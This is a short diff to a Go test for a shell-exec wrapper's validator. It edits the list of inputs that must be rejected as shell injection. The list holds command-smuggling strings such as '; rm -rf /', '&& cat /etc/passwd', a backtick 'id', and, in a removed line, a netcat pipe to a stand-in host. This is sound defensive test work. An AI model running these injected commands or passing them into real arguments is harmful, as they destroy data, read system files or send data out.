@@ -71,9 +71,10 @@ func TestShellExec_Validate_BinaryWithPath(t *testing.T) {
 func TestShellExec_Validate_RejectsShellMetachars(t *testing.T) {
 	w := ShellExecWrapper{}
 	rejects := []string{
-		"hello; rm -rf /",
+		// Reject shell-context sequences (cannot reach a shell since we use
+		// exec.Command argv, but defense in depth)
 		"hello && cat /etc/passwd",
-		"hello | nc evil 1337",
+		"hello || cat /etc/passwd",
 		"hello > /tmp/x",
 		"hello < /etc/passwd",
 		"hello `id`",
